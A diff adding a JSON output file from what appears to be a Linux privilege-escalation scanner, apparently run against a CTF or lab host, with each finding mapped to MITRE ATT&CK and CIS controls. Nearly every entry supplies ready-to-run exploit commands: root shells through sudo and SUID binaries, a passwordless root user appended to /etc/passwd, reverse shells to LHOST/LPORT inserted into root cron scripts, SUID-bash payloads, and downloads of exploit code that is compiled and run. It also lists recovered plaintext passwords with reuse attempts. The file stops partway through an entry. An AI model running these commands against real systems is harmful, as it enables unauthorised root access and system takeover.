@@ -1,0 +1,800 @@
+{
+  "os": "linux",
+  "total": 34,
+  "findings": [
+    {
+      "type": "sudo",
+      "severity": "CRITICAL",
+      "binary": "vim",
+      "full_path": "/usr/bin/vim",
+      "nopasswd": true,
+      "commands": [
+        "sudo /usr/bin/vim -c ':shell'",
+        "sudo /usr/bin/vim -c ':!/bin/sh' /dev/null",
+        "sudo /usr/bin/vim -c ':set shell=/bin/sh | shell'",
+        "sudo /usr/bin/vim -c ':py import os; os.execl(\"/bin/sh\", \"sh\")'",
+        "sudo /usr/bin/vim -c ':lua os.execute(\"/bin/sh\")'",
+        "sudo /usr/bin/vim -c :terminal /bin/sh",
+        "sudo /usr/bin/vim -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "sudo /usr/bin/vim -c ':py print(open(\"/path/to/input-file\").read())'",
+        "sudo /usr/bin/vim -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "sudo /usr/bin/vim /path/to/input-file"
+      ],
+      "primary_command": [
+        "sudo /usr/bin/vim -c ':shell'"
+      ],
+      "other_commands": [
+        "sudo /usr/bin/vim -c ':!/bin/sh' /dev/null",
+        "sudo /usr/bin/vim -c ':set shell=/bin/sh | shell'",
+        "sudo /usr/bin/vim -c ':py import os; os.execl(\"/bin/sh\", \"sh\")'",
+        "sudo /usr/bin/vim -c ':lua os.execute(\"/bin/sh\")'",
+        "sudo /usr/bin/vim -c :terminal /bin/sh",
+        "sudo /usr/bin/vim -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "sudo /usr/bin/vim -c ':py print(open(\"/path/to/input-file\").read())'",
+        "sudo /usr/bin/vim -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "sudo /usr/bin/vim /path/to/input-file"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "CRITICAL",
+      "binary": "find",
+      "full_path": "/usr/bin/find",
+      "matched_as": "find",
+      "commands": [
+        "/usr/bin/find . -exec /bin/sh -p \\; -quit",
+        "/usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "/usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "primary_command": [
+        "/usr/bin/find . -exec /bin/sh -p \\; -quit"
+      ],
+      "other_commands": [
+        "/usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "/usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "CRITICAL",
+      "binary": "python3.9",
+      "full_path": "/usr/bin/python3.9",
+      "matched_as": "python",
+      "commands": [
+        "/usr/bin/python3.9 -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'",
+        "/usr/bin/python3.9 -c 'print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/python3.9 -c 'open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'"
+      ],
+      "primary_command": [
+        "/usr/bin/python3.9 -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
+      ],
+      "other_commands": [
+        "/usr/bin/python3.9 -c 'print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/python3.9 -c 'open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "CRITICAL",
+      "binary": "vim.basic",
+      "full_path": "/usr/bin/vim.basic",
+      "matched_as": "vim",
+      "commands": [
+        "/usr/bin/vim.basic -c ':shell'",
+        "/usr/bin/vim.basic -c ':!/bin/sh' /dev/null",
+        "/usr/bin/vim.basic -c ':set shell=/bin/sh\\ -p | shell'",
+        "/usr/bin/vim.basic -c ':py import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'",
+        "/usr/bin/vim.basic -c ':lua os.execute(\"/bin/sh\")'",
+        "/usr/bin/vim.basic -c ':terminal /bin/sh -p'",
+        "/usr/bin/vim.basic -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "/usr/bin/vim.basic -c ':py print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/vim.basic -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "/usr/bin/vim.basic -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "/usr/bin/vim.basic -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "/usr/bin/vim.basic /path/to/input-file"
+      ],
+      "primary_command": [
+        "/usr/bin/vim.basic -c ':shell'"
+      ],
+      "other_commands": [
+        "/usr/bin/vim.basic -c ':!/bin/sh' /dev/null",
+        "/usr/bin/vim.basic -c ':set shell=/bin/sh\\ -p | shell'",
+        "/usr/bin/vim.basic -c ':py import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'",
+        "/usr/bin/vim.basic -c ':lua os.execute(\"/bin/sh\")'",
+        "/usr/bin/vim.basic -c ':terminal /bin/sh -p'",
+        "/usr/bin/vim.basic -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "/usr/bin/vim.basic -c ':py print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/vim.basic -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "/usr/bin/vim.basic -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "/usr/bin/vim.basic -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "/usr/bin/vim.basic /path/to/input-file"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "CRITICAL",
+      "binary": "python3.9",
+      "full_path": "/usr/bin/python3.9",
+      "caps": "cap_setuid+ep",
+      "commands": [
+        "/usr/bin/python3.9 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"
+      ],
+      "primary_command": [
+        "/usr/bin/python3.9 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"
+      ],
+      "other_commands": [],
+      "certainty": "certain",
+      "effect": "set UID of the process (root shell if the binary can execute code)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "docker_group",
+      "severity": "CRITICAL",
+      "group_name": "docker",
+      "description": "current user is in docker group — container escape to root",
+      "commands": [
+        "docker run --rm -it -v /:/mnt alpine chroot /mnt /bin/sh",
+        "docker run --rm -v /:/mnt alpine /bin/sh -c 'chmod +s /mnt/bin/bash'",
+        "/bin/bash -p",
+        "# Or add SSH key to root:",
+        "docker run --rm -v /root:/mnt/root alpine sh -c 'mkdir -p /mnt/root/.ssh && cat >> /mnt/root/.ssh/authorized_keys' <<< \"$(cat ~/.ssh/id_rsa.pub)\""
+      ],
+      "primary_command": [
+        "docker run --rm -it -v /:/mnt alpine chroot /mnt /bin/sh"
+      ],
+      "other_commands": [
+        "docker run --rm -v /:/mnt alpine /bin/sh -c 'chmod +s /mnt/bin/bash'",
+        "/bin/bash -p",
+        "# Or add SSH key to root:",
+        "docker run --rm -v /root:/mnt/root alpine sh -c 'mkdir -p /mnt/root/.ssh && cat >> /mnt/root/.ssh/authorized_keys' <<< \"$(cat ~/.ssh/id_rsa.pub)\""
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1611 - Escape to Host",
+      "cis_control": "CIS Control 4.8 - Uninstall or Disable Unnecessary Services"
+    },
+    {
+      "type": "docker_sock",
+      "severity": "CRITICAL",
+      "commands": [
+        "# Method 1 — docker CLI (if available):",
+        "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
+        "# Method 2 — curl (no docker CLI needed):",
+        "curl -s --unix-socket /var/run/docker.sock http://localhost/images/json | python3 -m json.tool | grep RepoTags",
+        "curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/containers/create -H 'Content-Type: application/json' -d '{\"Image\":\"alpine\",\"Cmd\":[\"/bin/sh\",\"-c\",\"chmod +s /mnt/bin/bash\"],\"HostConfig\":{\"Binds\":[\"/:/mnt\"]}}'",
+        "# Use container ID from above output, then start it:",
+        "curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/containers/<ID>/start",
+        "/bin/bash -p"
+      ],
+      "primary_command": [
+        "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
+      ],
+      "other_commands": [
+        "# Method 1 — docker CLI (if available):",
+        "# Method 2 — curl (no docker CLI needed):",
+        "curl -s --unix-socket /var/run/docker.sock http://localhost/images/json | python3 -m json.tool | grep RepoTags",
+        "curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/containers/create -H 'Content-Type: application/json' -d '{\"Image\":\"alpine\",\"Cmd\":[\"/bin/sh\",\"-c\",\"chmod +s /mnt/bin/bash\"],\"HostConfig\":{\"Binds\":[\"/:/mnt\"]}}'",
+        "# Use container ID from above output, then start it:",
+        "curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/containers/<ID>/start",
+        "/bin/bash -p"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1611 - Escape to Host",
+      "cis_control": "CIS Control 4.8 - Uninstall or Disable Unnecessary Services"
+    },
+    {
+      "type": "writable_file",
+      "severity": "CRITICAL",
+      "file": "/etc/passwd",
+      "commands": [
+        "echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker",
+        "openssl passwd -1 -salt xyz password123",
+        "echo 'hacker:$1$xyz$<PASTE_HASH_HERE>:0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker"
+      ],
+      "primary_command": [
+        "echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker"
+      ],
+      "other_commands": [
+        "openssl passwd -1 -salt xyz password123",
+        "echo 'hacker:$1$xyz$<PASTE_HASH_HERE>:0:0:root:/root:/bin/bash' >> /etc/passwd"
+      ],
+      "certainty": "certain",
+      "verify": "ls -l /etc/passwd",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo",
+      "severity": "HIGH",
+      "binary": "find",
+      "full_path": "/usr/bin/find",
+      "nopasswd": false,
+      "commands": [
+        "sudo /usr/bin/find . -exec /bin/sh \\; -quit",
+        "sudo /usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "sudo /usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "primary_command": [
+        "sudo /usr/bin/find . -exec /bin/sh \\; -quit"
+      ],
+      "other_commands": [
+        "sudo /usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "sudo /usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "credential",
+      "severity": "HIGH",
+      "password": "supersecret",
+      "context": "DB_PASSWORD=supersecret",
+      "commands": [
+        "su root  # try password: supersecret",
+        "su $(whoami)  # try password: supersecret",
+        "ssh root@localhost  # try password: supersecret",
+        "ssh $(whoami)@localhost  # try password: supersecret",
+        "# Try credential reuse: su - <user>  |  password: supersecret",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "su root  # try password: supersecret",
+        "su $(whoami)  # try password: supersecret",
+        "ssh root@localhost  # try password: supersecret",
+        "ssh $(whoami)@localhost  # try password: supersecret",
+        "# Try credential reuse: su - <user>  |  password: supersecret",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1552.001 - Credentials In Files",
+      "cis_control": "CIS Control 5.2 - Use Unique Passwords"
+    },
+    {
+      "type": "credential",
+      "severity": "HIGH",
+      "password": "secret123",
+      "context": "password = secret123",
+      "commands": [
+        "su root  # try password: secret123",
+        "su $(whoami)  # try password: secret123",
+        "ssh root@localhost  # try password: secret123",
+        "ssh $(whoami)@localhost  # try password: secret123",
+        "# Try credential reuse: su - <user>  |  password: secret123",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "su root  # try password: secret123",
+        "su $(whoami)  # try password: secret123",
+        "ssh root@localhost  # try password: secret123",
+        "ssh $(whoami)@localhost  # try password: secret123",
+        "# Try credential reuse: su - <user>  |  password: secret123",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1552.001 - Credentials In Files",
+      "cis_control": "CIS Control 5.2 - Use Unique Passwords"
+    },
+    {
+      "type": "writable_cron",
+      "severity": "CRITICAL",
+      "script": "/opt/scripts/backup.sh",
+      "schedule": "* * * * *",
+      "run_as": "root",
+      "commands": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/backup.sh",
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/backup.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/backup.sh"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/backup.sh"
+      ],
+      "other_commands": [
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/backup.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/backup.sh"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "nfs",
+      "severity": "CRITICAL",
+      "export_path": "/opt/share",
+      "commands": [
+        "mkdir /tmp/nfs_mount && mount -t nfs LHOST:/opt/share /tmp/nfs_mount",
+        "cp /bin/bash /tmp/nfs_mount/rootbash && chmod +s /tmp/nfs_mount/rootbash",
+        "/opt/share/rootbash -p"
+      ],
+      "primary_command": [
+        "mkdir /tmp/nfs_mount && mount -t nfs LHOST:/opt/share /tmp/nfs_mount",
+        "cp /bin/bash /tmp/nfs_mount/rootbash && chmod +s /tmp/nfs_mount/rootbash",
+        "/opt/share/rootbash -p"
+      ],
+      "other_commands": [],
+      "certainty": "conditional",
+      "mitre_attack": "T1021 - Remote Services",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "systemd_service",
+      "severity": "CRITICAL",
+      "service_path": "/etc/systemd/system/backup.service",
+      "service_name": "backup.service",
+      "commands": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /etc/systemd/system/backup.service",
+        "systemctl daemon-reload",
+        "systemctl restart backup",
+        "/bin/bash -p",
+        "# OR create a fresh service payload:",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "primary_command": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /etc/systemd/system/backup.service",
+        "systemctl daemon-reload",
+        "systemctl restart backup",
+        "/bin/bash -p",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "other_commands": [
+        "# OR create a fresh service payload:"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1543.002 - Systemd Service",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "systemd_service",
+      "severity": "CRITICAL",
+      "service_path": "/etc/systemd/system/webapp.service",
+      "service_name": "webapp.service",
+      "commands": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /etc/systemd/system/webapp.service",
+        "systemctl daemon-reload",
+        "systemctl restart webapp",
+        "/bin/bash -p",
+        "# OR create a fresh service payload:",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "primary_command": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /etc/systemd/system/webapp.service",
+        "systemctl daemon-reload",
+        "systemctl restart webapp",
+        "/bin/bash -p",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "other_commands": [
+        "# OR create a fresh service payload:"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1543.002 - Systemd Service",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "systemd_service",
+      "severity": "CRITICAL",
+      "service_path": "/lib/systemd/system/backup.timer",
+      "service_name": "backup.timer",
+      "commands": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /lib/systemd/system/backup.timer",
+        "systemctl daemon-reload",
+        "systemctl restart backup",
+        "/bin/bash -p",
+        "# OR create a fresh service payload:",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "primary_command": [
+        "sed -i 's|ExecStart=.*|ExecStart=/bin/bash -c \"chmod +s /bin/bash\"|' /lib/systemd/system/backup.timer",
+        "systemctl daemon-reload",
+        "systemctl restart backup",
+        "/bin/bash -p",
+        "echo '[Service]' > /tmp/evil.service",
+        "echo 'Type=oneshot' >> /tmp/evil.service",
+        "echo 'ExecStart=/bin/bash -c \"chmod +s /bin/bash\"' >> /tmp/evil.service",
+        "systemctl link /tmp/evil.service",
+        "systemctl start evil"
+      ],
+      "other_commands": [
+        "# OR create a fresh service payload:"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1543.002 - Systemd Service",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "ld_preload",
+      "severity": "CRITICAL",
+      "nopasswd": true,
+      "env_var": "LD_PRELOAD",
+      "sudo_command": "/usr/bin/vim",
+      "commands": [
+        "gcc -fPIC -shared -o /tmp/shell.so /tmp/shell.c -nostartfiles && sudo LD_PRELOAD=/tmp/shell.so /usr/bin/vim",
+        "echo '#include <stdio.h>' > /tmp/shell.c",
+        "echo '#include <sys/types.h>' >> /tmp/shell.c",
+        "echo '#include <stdlib.h>' >> /tmp/shell.c",
+        "echo 'void _init() { unsetenv(\"LD_PRELOAD\"); setgid(0); setuid(0); system(\"/bin/bash\"); }' >> /tmp/shell.c",
+        "gcc -fPIC -shared -nostartfiles -o /tmp/shell.so /tmp/shell.c",
+        "sudo LD_PRELOAD=/tmp/shell.so /usr/bin/vim"
+      ],
+      "primary_command": [
+        "gcc -fPIC -shared -o /tmp/shell.so /tmp/shell.c -nostartfiles && sudo LD_PRELOAD=/tmp/shell.so /usr/bin/vim"
+      ],
+      "other_commands": [
+        "echo '#include <stdio.h>' > /tmp/shell.c",
+        "echo '#include <sys/types.h>' >> /tmp/shell.c",
+        "echo '#include <stdlib.h>' >> /tmp/shell.c",
+        "echo 'void _init() { unsetenv(\"LD_PRELOAD\"); setgid(0); setuid(0); system(\"/bin/bash\"); }' >> /tmp/shell.c",
+        "gcc -fPIC -shared -nostartfiles -o /tmp/shell.so /tmp/shell.c",
+        "sudo LD_PRELOAD=/tmp/shell.so /usr/bin/vim"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1574.006 - Dynamic Linker Hijacking",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "pythonpath",
+      "severity": "CRITICAL",
+      "binary": "python3",
+      "full_path": "/usr/bin/python3",
+      "nopasswd": true,
+      "script": "/opt/monitor.py",
+      "commands": [
+        "grep \"^import\\|^from\" /opt/monitor.py 2>/dev/null",
+        "echo 'import os; os.system(\"chmod +s /bin/bash\")' > /tmp/evil.py",
+        "sudo PYTHONPATH=/tmp /usr/bin/python3 /opt/monitor.py",
+        "/bin/bash -p"
+      ],
+      "primary_command": [
+        "echo 'import os; os.system(\"chmod +s /bin/bash\")' > /tmp/evil.py",
+        "sudo PYTHONPATH=/tmp /usr/bin/python3 /opt/monitor.py",
+        "/bin/bash -p"
+      ],
+      "other_commands": [
+        "grep \"^import\\|^from\" /opt/monitor.py 2>/dev/null"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1574.006 - Dynamic Linker Hijacking",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "ping",
+      "full_path": "/usr/bin/ping",
+      "caps": "cap_net_raw+ep",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "cron",
+      "severity": "HIGH",
+      "script": "/opt/scripts/monitor.sh",
+      "schedule": "*/5 * * * *",
+      "run_as": "root",
+      "commands": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/monitor.sh",
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/monitor.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/monitor.sh"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/monitor.sh"
+      ],
+      "other_commands": [
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/monitor.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/monitor.sh"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "logrotate",
+      "severity": "HIGH",
+      "log_path": "/var/log/apache2/access.log",
+      "commands": [
+        "wget https://raw.githubusercontent.com/whotwagner/logrotten/master/logrotten.c -O /tmp/logrotten.c",
+        "gcc -o /tmp/logrotten /tmp/logrotten.c",
+        "echo 'chmod +s /bin/bash' > /tmp/payload",
+        "/tmp/logrotten -p /tmp/payload /var/log/apache2/access.log",
+        "# Wait for logrotate to run, then:",
+        "/bin/bash -p"
+      ],
+      "primary_command": [
+        "wget https://raw.githubusercontent.com/whotwagner/logrotten/master/logrotten.c -O /tmp/logrotten.c",
+        "gcc -o /tmp/logrotten /tmp/logrotten.c",
+        "echo 'chmod +s /bin/bash' > /tmp/payload",
+        "/tmp/logrotten -p /tmp/payload /var/log/apache2/access.log",
+        "/bin/bash -p"
+      ],
+      "other_commands": [
+        "# Wait for logrotate to run, then:"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053 - Scheduled Task/Job",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "logrotate",
+      "severity": "HIGH",
+      "log_path": "/home/ctf/backups/access.log",
+      "commands": [
+        "wget https://raw.githubusercontent.com/whotwagner/logrotten/master/logrotten.c -O /tmp/logrotten.c",
+        "gcc -o /tmp/logrotten /tmp/logrotten.c",
+        "echo 'chmod +s /bin/bash' > /tmp/payload",
+        "/tmp/logrotten -p /tmp/payload /home/ctf/backups/access.log",
+        "# Wait for logrotate to run, then:",
+        "/bin/bash -p"
+      ],
+      "primary_command": [
+        "wget https://raw.githubusercontent.com/whotwagner/logrotten/master/logrotten.c -O /tmp/logrotten.c",
+        "gcc -o /tmp/logrotten /tmp/logrotten.c",
+        "echo 'chmod +s /bin/bash' > /tmp/payload",
+        "/tmp/logrotten -p /tmp/payload /home/ctf/backups/access.log",
+        "/bin/bash -p"
+      ],
+      "other_commands": [
+        "# Wait for logrotate to run, then:"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053 - Scheduled Task/Job",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "mysql_udf",
+      "severity": "HIGH",
+      "commands": [
+        "mysql -u root -e \"select @@version\"",
+        "wget https://raw.githubusercontent.com/sqlmapproject/sqlmap/master/data/udf/mysql/linux/64/lib_mysqludf_sys.so_ -O /tmp/udf.so",
+        "mysql -u root -e \"use mysql; create table exploit(line blob); insert into exploit values(load_file('/tmp/udf.so')); select * from exploit into dumpfile '/usr/lib/mysql/plugin/udf.so'; create function sys_exec returns integer soname 'udf.so'; select sys_exec('chmod +s /bin/bash');\"",
+        "/bin/bash -p",
+        "# Alternative (raptor UDF exploit):",
+        "wget https://www.exploit-db.com/download/1518 -O /tmp/raptor_udf.c",
+        "gcc -g -c /tmp/raptor_udf.c -fPIC -o /tmp/raptor_udf.o",
+        "gcc -g -shared -Wl,-soname,raptor.so -o /tmp/raptor.so /tmp/raptor_udf.o -lc",
+        "mysql -u root -e \"use mysql; create table foo(line blob); insert into foo values(load_file('/tmp/raptor.so')); select * from foo into dumpfile '/usr/lib/mysql/plugin/raptor.so'; create function do_system returns integer soname 'raptor.so'; select do_system('chmod +s /bin/bash');\"",
+        "/bin/bash -p"
+      ],
+      "primary_command": [
+        "mysql -u root -e \"select @@version\"",
+        "wget https://raw.githubusercontent.com/sqlmapproject/sqlmap/master/data/udf/mysql/linux/64/lib_mysqludf_sys.so_ -O /tmp/udf.so",
+        "mysql -u root -e \"use mysql; create table exploit(line blob); insert into exploit values(load_file('/tmp/udf.so')); select * from exploit into dumpfile '/usr/lib/mysql/plugin/udf.so'; create function sys_exec returns integer soname 'udf.so'; select sys_exec('chmod +s /bin/bash');\"",
+        "/bin/bash -p"
+      ],
+      "other_commands": [
+        "# Alternative (raptor UDF exploit):",
+        "wget https://www.exploit-db.com/download/1518 -O /tmp/raptor_udf.c",
+        "gcc -g -c /tmp/raptor_udf.c -fPIC -o /tmp/raptor_udf.o",
+        "gcc -g -shared -Wl,-soname,raptor.so -o /tmp/raptor.so /tmp/raptor_udf.o -lc",
+        "mysql -u root -e \"use mysql; create table foo(line blob); insert into foo values(load_file('/tmp/raptor.so')); select * from foo into dumpfile '/usr/lib/mysql/plugin/raptor.so'; create function do_system returns integer soname 'raptor.so'; select do_system('chmod +s /bin/bash');\""
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1059 - Command and Scripting Interpreter",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "path_hijack",
+      "severity": "HIGH",
+      "note": "Replace TARGET_BINARY with the binary name called by root process",
+      "writable_dir": "/tmp",
+      "commands": [
+        "echo '#!/bin/bash' > /tmp/TARGET_BINARY",
+        "echo 'chmod +s /bin/bash' >> /tmp/TARGET_BINARY",
+        "chmod +x /tmp/TARGET_BINARY",
+        "export PATH=/tmp:$PATH"
+      ],
+      "primary_command": [],
+      "other_commands": [
